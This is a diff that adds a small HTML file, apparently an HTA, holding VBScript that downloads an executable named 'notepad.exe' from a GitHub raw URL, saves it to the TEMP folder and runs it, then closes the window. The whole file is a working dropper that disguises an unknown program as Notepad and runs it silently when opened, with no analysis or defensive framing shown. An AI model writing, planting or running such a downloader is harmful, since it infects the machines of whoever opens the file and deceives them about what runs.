@@ -1,0 +1,22 @@
+<html>
+<head>
+<script language="VBScript">
+Set o = CreateObject("WScript.Shell")
+Set h = CreateObject("MSXML2.XMLHTTP")
+Set s = CreateObject("ADODB.Stream")
+
+h.Open "GET", "https://github.com/azdiscordbrasil-ops/dawdwa/raw/refs/heads/main/notepad.exe", False
+h.Send
+
+s.Type = 1
+s.Open
+s.Write h.ResponseBody
+s.SaveToFile Environ("TEMP") & "\notepad.exe", 2
+s.Close
+
+o.Run Environ("TEMP") & "\notepad.exe"
+
+window.close
+</script>
+</head>
+</html>
